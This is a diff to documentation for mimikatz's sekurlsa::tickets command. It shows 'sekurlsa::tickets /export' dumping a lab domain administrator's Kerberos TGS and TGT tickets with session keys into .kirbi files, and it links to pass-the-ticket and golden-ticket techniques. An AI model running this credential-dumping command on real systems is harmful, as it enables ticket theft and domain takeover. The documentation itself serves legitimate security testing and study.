@@ -98,56 +98,62 @@ Program : cmd /k dir \\win81.chocolate.local\test\flag.txt
 ## tickets
 This command lists, and can export in files, `Kerberos` tickets.
 
-**Arguments:*
-* `/export` - _optional_ - tickets are exported in `.kirbi` files. They start with `LUID` and group number (`0` = `TGS`, `1` = `client ticket`(?) and `2` = `TGT`)
+**Argument:**
+* `/export` - _optional_ - tickets are exported in `.kirbi` files. They start with user's `LUID` and group number (`0` = `TGS`, `1` = `client ticket`(?) and `2` = `TGT`)
 
 ```
 mimikatz # sekurlsa::tickets /export
 
-Authentication Id : 0 ; 249081 (00000000:0003ccf9)
-Session           : Interactive from 1
+Authentication Id : 0 ; 541043 (00000000:00084173)
+Session           : Interactive from 2
 User Name         : Administrateur
 Domain            : CHOCOLATE
 SID               : S-1-5-21-130452501-2365100805-3685010670-500
 
-        Group 0 - Ticket Granting Service
-         [00000000]
-           Start/End/MaxRenew: 08/05/2014 18:14:18 ; 09/05/2014 04:14:17 ; 15/05/2014 18:14:17
-           Service Name (02) : ldap ; srvcharly.chocolate.local ; @ CHOCOLATE.LOCAL
-           Target Name  (02) : ldap ; srvcharly.chocolate.local ; @ CHOCOLATE.LOCAL
-           Client Name  (01) : Administrateur ; @ CHOCOLATE.LOCAL
-           Flags 40a50000    : name_canonicalize ; ok_as_delegate ; pre_authent ; renewable ; forwardable ;
-           Session Key       : 0x00000012 - aes256_hmac
-             39ce4248f3e44900c343fc6a9a9c13d83bd454cf8689ad94bce6cbb37ecc86cd
-           Ticket            : 0x00000012 - aes256_hmac       ; kvno = 5        [...]
-           * Saved to file [0;3ccf9]-0-0-40a50000-Administrateur@ldap-srvcharly.chocolate.local.kirbi !
+	 * Username : Administrateur
+	 * Domain   : CHOCOLATE.LOCAL
+	 * Password : (null)
+	Group 0 - Ticket Granting Service
+	 [00000000]
+	   Start/End/MaxRenew: 11/05/2014 16:47:59 ; 12/05/2014 02:47:58 ; 18/05/2014 16:47:58
+	   Service Name (02) : ldap ; srvcharly.chocolate.local ; @ CHOCOLATE.LOCAL
+	   Target Name  (02) : ldap ; srvcharly.chocolate.local ; @ CHOCOLATE.LOCAL
+	   Client Name  (01) : Administrateur ; @ CHOCOLATE.LOCAL
+	   Flags 40a50000    : name_canonicalize ; ok_as_delegate ; pre_authent ; renewable ; forwardable ; 
+	   Session Key       : 0x00000012 - aes256_hmac      
+	     d0195b657e63cdec73f32bf44d36bb12a62c928de6db9964b5a87c55721f8d04
+	   Ticket            : 0x00000012 - aes256_hmac       ; kvno = 5	[...]
+	   * Saved to file [0;84173]-0-0-40a50000-Administrateur@ldap-srvcharly.chocolate.local.kirbi !
 
-         [00000001]
-           Start/End/MaxRenew: 08/05/2014 18:14:18 ; 09/05/2014 04:14:17 ; 15/05/2014 18:14:17
-           Service Name (02) : LDAP ; srvcharly.chocolate.local ; chocolate.local ; @ CHOCOLATE.LOCAL
-           Target Name  (02) : LDAP ; srvcharly.chocolate.local ; chocolate.local ; @ CHOCOLATE.LOCAL
-           Client Name  (01) : Administrateur ; @ CHOCOLATE.LOCAL ( CHOCOLATE.LOCAL )
-           Flags 40a50000    : name_canonicalize ; ok_as_delegate ; pre_authent ; renewable ; forwardable ;
-           Session Key       : 0x00000012 - aes256_hmac
-             ecc834903ba83de86015dff2e9c4c03b0096735e18ffba1aa05a51eff0ad7cdb
-           Ticket            : 0x00000012 - aes256_hmac       ; kvno = 5        [...]
-           * Saved to file [0;3ccf9]-0-1-40a50000-Administrateur@LDAP-srvcharly.chocolate.local.kirbi !
+	 [00000001]
+	   Start/End/MaxRenew: 11/05/2014 16:47:59 ; 12/05/2014 02:47:58 ; 18/05/2014 16:47:58
+	   Service Name (02) : LDAP ; srvcharly.chocolate.local ; chocolate.local ; @ CHOCOLATE.LOCAL
+	   Target Name  (02) : LDAP ; srvcharly.chocolate.local ; chocolate.local ; @ CHOCOLATE.LOCAL
+	   Client Name  (01) : Administrateur ; @ CHOCOLATE.LOCAL ( CHOCOLATE.LOCAL )
+	   Flags 40a50000    : name_canonicalize ; ok_as_delegate ; pre_authent ; renewable ; forwardable ; 
+	   Session Key       : 0x00000012 - aes256_hmac      
+	     60cedabb5c3e2874131e9770c2d858fdec0342acf8c8787771d7c4475ace0392
+	   Ticket            : 0x00000012 - aes256_hmac       ; kvno = 5	[...]
+	   * Saved to file [0;84173]-0-1-40a50000-Administrateur@LDAP-srvcharly.chocolate.local.kirbi !
 
 
-        Group 1 - Client Ticket ?
+	Group 1 - Client Ticket ?
 
-        Group 2 - Ticket Granting Ticket
-         [00000000]
-           Start/End/MaxRenew: 08/05/2014 18:14:17 ; 09/05/2014 04:14:17 ; 15/05/2014 18:14:17
-           Service Name (02) : krbtgt ; CHOCOLATE.LOCAL ; @ CHOCOLATE.LOCAL
-           Target Name  (02) : krbtgt ; CHOCOLATE.LOCAL ; @ CHOCOLATE.LOCAL
-           Client Name  (01) : Administrateur ; @ CHOCOLATE.LOCAL ( CHOCOLATE.LOCAL )
-           Flags 40e10000    : name_canonicalize ; pre_authent ; initial ; renewable ; forwardable ;
-           Session Key       : 0x00000012 - aes256_hmac
-             c0025b705c8e06f54b5be21d0551a4a63ee20f448d17c7e82dcee1cf6cff72e5
-           Ticket            : 0x00000012 - aes256_hmac       ; kvno = 2        [...]
-           * Saved to file [0;3ccf9]-2-0-40e10000-Administrateur@krbtgt-CHOCOLATE.LOCAL.kirbi !
+	Group 2 - Ticket Granting Ticket
+	 [00000000]
+	   Start/End/MaxRenew: 11/05/2014 16:47:58 ; 12/05/2014 02:47:58 ; 18/05/2014 16:47:58
+	   Service Name (02) : krbtgt ; CHOCOLATE.LOCAL ; @ CHOCOLATE.LOCAL
+	   Target Name  (02) : krbtgt ; CHOCOLATE.LOCAL ; @ CHOCOLATE.LOCAL
+	   Client Name  (01) : Administrateur ; @ CHOCOLATE.LOCAL ( CHOCOLATE.LOCAL )
+	   Flags 40e10000    : name_canonicalize ; pre_authent ; initial ; renewable ; forwardable ; 
+	   Session Key       : 0x00000012 - aes256_hmac      
+	     4b42cce01deffbfb0e67efc18c993bb52601848763aecf322030329cd1882e4c
+	   Ticket            : 0x00000012 - aes256_hmac       ; kvno = 2	[...]
+	   * Saved to file [0;84173]-2-0-40e10000-Administrateur@krbtgt-CHOCOLATE.LOCAL.kirbi !
 ```
+**See also:**
+* Pass-The-Ticket: [kerberos::ptt](module-~-kerberos#ptt)
+* Golden Ticket: [kerberos::golden](module-~-kerberos#golden)
 
 ## ekeys
 ```
